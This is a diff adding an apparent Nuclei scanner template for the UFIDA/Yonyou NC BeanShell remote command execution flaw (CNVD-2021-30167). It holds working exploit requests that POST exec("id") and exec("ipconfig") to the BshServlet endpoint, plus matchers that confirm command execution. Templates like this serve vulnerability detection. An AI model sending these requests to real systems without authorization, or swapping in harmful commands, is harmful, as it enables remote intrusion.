@@ -1,0 +1,49 @@
+id: CNVD-2021-30167
+info:
+  name: UFIDA NC BeanShell Remote Command Execution
+  severity: critical
+  tags:
+  - cnvd2021
+  - cnvd
+  - beanshell
+  - rce
+  - yonyou
+  - vuln
+requests:
+- raw:
+  - 'POST /servlet/~ic/bsh.servlet.BshServlet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    bsh.script=exec("id");
+
+    '
+  - 'POST /servlet/~ic/bsh.servlet.BshServlet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    bsh.script=exec("ipconfig");
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=
+    - Windows IP
+  - type: word
+    part: body
+    condition: or
+    words:
+    - BeanShell Test Servlet
+  - type: status
+    status:
+    - 200
